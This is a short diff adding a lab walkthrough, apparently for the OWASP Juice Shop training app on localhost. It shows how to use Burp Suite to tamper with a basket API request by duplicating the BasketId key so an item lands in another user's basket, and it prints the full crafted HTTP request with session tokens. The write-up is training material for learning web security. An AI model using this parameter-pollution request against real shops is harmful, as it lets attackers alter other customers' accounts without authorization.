@@ -1,0 +1,28 @@
+open Burpsuite proxy and then add any item to your cart/basket
+
+then go to burpsuite and click on forward untill you find POST request containing information about the basket item which is added at last of the request.
+
+Send to repeater this request 
+
+and try to manipulate the by changing the different productId and Inclcude Different BasketId at the end of dictionary once more time to manipulate the current Basket and add item to another user's basket in our case it's BasketId 2 user
+
+POST /api/BasketItems/ HTTP/1.1
+Host: localhost:3000
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImJlbmRlckBqdWljZS1zaC5vcCIsInBhc3N3b3JkIjoiMGMzNmU1MTdlM2ZhOTVhYWJmMWJiZmZjNjc0NGE0ZWYiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiIiwicHJvZmlsZUltYWdlIjoiYXNzZXRzL3B1YmxpYy9pbWFnZXMvdXBsb2Fkcy9kZWZhdWx0LnN2ZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNS0wOS0wNyAwNToxNDo1MC4zOTcgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNS0wOS0wNyAwNToxNDo1MC4zOTcgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiaWF0IjoxNzU3MjIyNDQzfQ.mSxQvj6GKAI_35m-2mM2TF1Jo3Z7LD4stCwBiE2gg9517RjoNzPuLwwPplYVpJgnsjoMbknIq8gVi8jGR69nJOGAsakgRGdWlSX92IRSvYicjwW2us8y7d7bPqjFAtBzqxKgqT-YwZ9Gi6cLKJNv1YO1KRDw05tIOmbC2b3gNkw
+Content-Type: application/json
+Content-Length: 61
+Origin: http://localhost:3000
+Connection: keep-alive
+Referer: http://localhost:3000/
+Cookie: language=en; welcomebanner_status=dismiss; continueCode=6mujhgtNCKilSjHotwcJIQTEirfkH2hD6uBBhQ9tDpIYeT8PH5Zu7QhbRIL8Fk7tmnSDZU3JTLLI1DU3gfjafOMHLXuRVhDBtm2Trvs5J; cookieconsent_status=dismiss; continueCodeFindIt=GldbBKJzQPNyeLkY1w8OECQH2ocdRuDgIzefjNh3wZn9DOapRVM63q52og7r; continueCodeFixIt=k7o2l07nmYoMODVLNJyrq5lWQ4Pz1OqA38bEjd9wvB6XgGpk0Z2ReKMNXPwy; token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImJlbmRlckBqdWljZS1zaC5vcCIsInBhc3N3b3JkIjoiMGMzNmU1MTdlM2ZhOTVhYWJmMWJiZmZjNjc0NGE0ZWYiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiIiwicHJvZmlsZUltYWdlIjoiYXNzZXRzL3B1YmxpYy9pbWFnZXMvdXBsb2Fkcy9kZWZhdWx0LnN2ZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNS0wOS0wNyAwNToxNDo1MC4zOTcgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNS0wOS0wNyAwNToxNDo1MC4zOTcgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiaWF0IjoxNzU3MjIyNDQzfQ.mSxQvj6GKAI_35m-2mM2TF1Jo3Z7LD4stCwBiE2gg9517RjoNzPuLwwPplYVpJgnsjoMbknIq8gVi8jGR69nJOGAsakgRGdWlSX92IRSvYicjwW2us8y7d7bPqjFAtBzqxKgqT-YwZ9Gi6cLKJNv1YO1KRDw05tIOmbC2b3gNkw
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+
+{"ProductId":20,"BasketId":"3","quantity":1,BasketId":"2"}
+
+Yoou can check the change by clicking on inspecct in Basket section and then click on "storage tab" then click on "Session Storage" and in that change the BasketId to your target ip in our case "bid:2". Now you will the see the basket items of user 2 cart and also the item you have included into thier cart.
